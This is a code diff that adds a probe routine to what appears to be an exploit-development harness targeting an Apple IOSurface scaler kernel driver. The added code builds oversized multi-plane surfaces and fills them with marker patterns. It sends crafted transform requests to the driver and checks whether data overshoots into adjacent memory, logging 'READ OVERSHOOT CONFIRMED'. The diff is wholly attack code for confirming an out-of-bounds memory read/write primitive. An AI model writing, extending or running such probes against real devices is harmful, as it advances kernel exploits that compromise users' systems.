@@ -632,6 +632,31 @@ static IOSurfaceRef make_420f_dst(uint32_t w) {
         @"IOSurfacePlaneInfo": @[ p0, p1, p2 ] });
 }
 
+static IOSurfaceRef make_420f_dst4(uint32_t w) {
+    // 4-plane destination: p3 covers the read/metadata overshoot past p2.
+    uint32_t h = 4096;
+    size_t p0sz = (size_t)w * h;
+    size_t p1sz = (size_t)(w / 2) * 2048;
+    size_t p2sz = (size_t)w * 1024;
+    size_t p3sz = (size_t)w * 64;  // 256 KiB for w=4096, covers +0x18000
+    NSDictionary *p0 = @{ @"IOSurfacePlaneWidth": @(w), @"IOSurfacePlaneHeight": @(h),
+                          @"IOSurfacePlaneBytesPerRow": @(w), @"IOSurfacePlaneOffset": @0,
+                          @"IOSurfacePlaneSize": @(p0sz) };
+    NSDictionary *p1 = @{ @"IOSurfacePlaneWidth": @(w / 2), @"IOSurfacePlaneHeight": @2048,
+                          @"IOSurfacePlaneBytesPerRow": @(w / 2), @"IOSurfacePlaneOffset": @(p0sz),
+                          @"IOSurfacePlaneSize": @(p1sz) };
+    NSDictionary *p2 = @{ @"IOSurfacePlaneWidth": @(w), @"IOSurfacePlaneHeight": @1024,
+                          @"IOSurfacePlaneBytesPerRow": @(w), @"IOSurfacePlaneOffset": @(p0sz + p1sz),
+                          @"IOSurfacePlaneSize": @(p2sz) };
+    NSDictionary *p3 = @{ @"IOSurfacePlaneWidth": @(w), @"IOSurfacePlaneHeight": @64,
+                          @"IOSurfacePlaneBytesPerRow": @(w), @"IOSurfacePlaneOffset": @(p0sz + p1sz + p2sz),
+                          @"IOSurfacePlaneSize": @(p3sz) };
+    return gIOSurfaceCreate((__bridge CFDictionaryRef)@{
+        @"IOSurfaceWidth": @(w), @"IOSurfaceHeight": @(h),
+        @"IOSurfacePixelFormat": @(0x34323066),
+        @"IOSurfacePlaneInfo": @[ p0, p1, p2, p3 ] });
+}
+
 static IOSurfaceRef make_420f_dst_noabsorb(uint32_t w) {
     // Two-plane destination: chroma (p1) is the last plane, so the stride
     // overshoot leaves the IOSurface allocation and lands in the next DART page.
@@ -1071,10 +1096,89 @@ static int run_read_matrix(void) {
     return 0;
 }
 
+static int run_readA_matrix(void) {
+    if (!load_iosurface()) return -1;
+    if (!gIOSurfaceGetID || !gIOSurfaceGetBaseAddressOfPlane) {
+        log_both("readA2: missing IOSurface plane symbols");
+        return -1;
+    }
+
+    io_service_t svc = 0;
+    io_connect_t conn = open_scaler_session(&svc);
+    if (!conn) return -1;
+
+    const uint32_t widths[] = { 1024, 4096 };
+    const uint32_t marker = 0xDEADBEEFu;
+    const uint32_t p3mark = 0xCAFEBABEu;
+
+    for (size_t wi = 0; wi < sizeof(widths)/sizeof(widths[0]); wi++) {
+        uint32_t w = widths[wi];
+        IOSurfaceRef src = make_420f_src(w);
+        IOSurfaceRef dst = (w == 1024) ? make_420f_dst(w) : make_420f_dst4(w);
+        if (!src || !dst) {
+            log_both("readA2: create fail w=%u src=%p dst=%p", w, src, dst);
+            if (src) CFRelease(src);
+            if (dst) CFRelease(dst);
+            continue;
+        }
+        uint8_t *s0 = (uint8_t *)gIOSurfaceGetBaseAddressOfPlane(src, 0);
+        uint8_t *s1 = (uint8_t *)gIOSurfaceGetBaseAddressOfPlane(src, 1);
+        uint8_t *s2 = (uint8_t *)gIOSurfaceGetBaseAddressOfPlane(src, 2);
+        uint8_t *d0 = (uint8_t *)gIOSurfaceGetBaseAddressOfPlane(dst, 0);
+        uint8_t *d1 = (uint8_t *)gIOSurfaceGetBaseAddressOfPlane(dst, 1);
+        uint8_t *d3 = (w == 1024) ? NULL : (uint8_t *)gIOSurfaceGetBaseAddressOfPlane(dst, 3);
+        size_t p0sz = (size_t)w * 16, p1sz = (size_t)(w / 2) * 8, p2sz = (size_t)w * 2;
+        size_t dp0sz = (size_t)w * 4096, dp1sz = (size_t)(w / 2) * 2048;
+        size_t p3sz = (size_t)w * 64;
+
+        gIOSurfaceLock(src, 0, NULL);
+        if (s0) memset(s0, 0x5A, p0sz);
+        if (s1) memset(s1, 0x5A, p1sz);
+        if (s2) for (size_t i = 0; i + 4 <= p2sz; i += 4) memcpy(s2 + i, &marker, 4);
+        gIOSurfaceUnlock(src, 0, NULL);
+        gIOSurfaceLock(dst, 0, NULL);
+        if (d0) memset(d0, 0xCC, dp0sz);
+        if (d1) memset(d1, 0xCC, dp1sz);
+        if (d3) for (size_t i = 0; i + 4 <= p3sz; i += 4) memcpy(d3 + i, &p3mark, 4);
+        gIOSurfaceUnlock(dst, 0, NULL);
+
+        uint8_t q[0x1b0];
+        uint32_t cmd = 0;
+        build_transform_request(q, gIOSurfaceGetID(src), gIOSurfaceGetID(dst), (int32_t)w, 16, 4080);
+        mark_case("readA2", w == 1024 ? "3-plane" : "4-plane-p3", (int64_t)w, 0, 0, 0);
+        kern_return_t kr = IOConnectCallStructMethod(conn, 1, q, sizeof(q), NULL, NULL);
+        log_case("readA2", w == 1024 ? "3-plane" : "4-plane-p3", (int64_t)w, 0, 0, 0, kr, cmd);
+
+        if (kr == KERN_SUCCESS && d1) {
+            gIOSurfaceLock(dst, 0, NULL);
+            size_t hits = count_u32_pattern(d1, dp1sz, marker);
+            size_t p3changed = 0;
+            if (d3) {
+                for (size_t i = 0; i + 4 <= p3sz; i += 4) {
+                    uint32_t v;
+                    memcpy(&v, d3 + i, 4);
+                    if (v != p3mark) p3changed++;
+                }
+            }
+            gIOSurfaceUnlock(dst, 0, NULL);
+            log_both("readA2: w=%u marker_hits=%zu p3_changed=%zu", w, hits, p3changed);
+            if (hits > 0) log_both("readA2: READ OVERSHOOT CONFIRMED w=%u", w);
+            if (p3changed > 0) log_both("readA2: P3 READ/WRITE EFFECT w=%u changed=%zu", w, p3changed);
+        }
+        CFRelease(src);
+        CFRelease(dst);
+    }
+
+    IOServiceClose(conn);
+    IOObjectRelease(svc);
+    return 0;
+}
+
 int run_scaler_probe(int full) {
     if (full == 5) return run_direct_probe();
     if (full == 6) return run_direct_cross();
     if (full == 7) return run_read_matrix();
+    if (full == 8) return run_readA_matrix();
 
     BOOL ios_ok = load_iosurface();
     BOOL acc_ok = load_accelerator();
